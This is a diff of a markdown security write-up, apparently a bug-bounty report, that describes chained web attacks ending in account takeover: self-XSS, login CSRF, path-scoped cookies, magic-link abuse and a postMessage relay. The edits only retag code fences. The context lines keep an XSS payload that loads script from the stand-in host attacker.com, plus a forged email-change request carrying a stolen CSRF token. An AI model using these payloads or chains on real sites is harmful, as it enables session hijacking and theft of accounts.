@@ -48,7 +48,7 @@ Login CSRF → victim enters attacker session → XSS fires → CSRF token stole
 
 ### Step 1 — Store XSS Payload
 
-```
+```text
 attacker+<script src="https://attacker.com/exploit.js"></script>@xss.com
 ```
 
@@ -101,7 +101,7 @@ csrf_token=<STOLEN>&new_email=attacker@attacker.com
 
 ### Chain Summary
 
-```
+```text
 Self-XSS in attacker dashboard → Login CSRF → victim enters attacker session
 → JS sets path-scoped session cookie → victim logs out, re-authenticates as admin
 → navigates to dashboard path → path-scoped cookie takes precedence
@@ -162,7 +162,7 @@ If login CSRF patched, path-scoped cookie attack works if admin uses
 
 ### Chain Summary
 
-```
+```text
 Store XSS payload in profile → programmatically request Quick Login magic link
 → Gmail API + Google Apps Script extracts link within 10-minute window
 → victim browser redirected to magic link → logs into attacker account → XSS fires
@@ -237,7 +237,7 @@ Login email, returns extracted magic link.
 
 ### Chain Summary
 
-```
+```text
 Login CSRF → victim enters attacker session → Attacker's nonce enables billing endpoint
 → XSS in third-party payment provider relays postMessage to parent
 → Parent DOM injection → JS execution on main domain
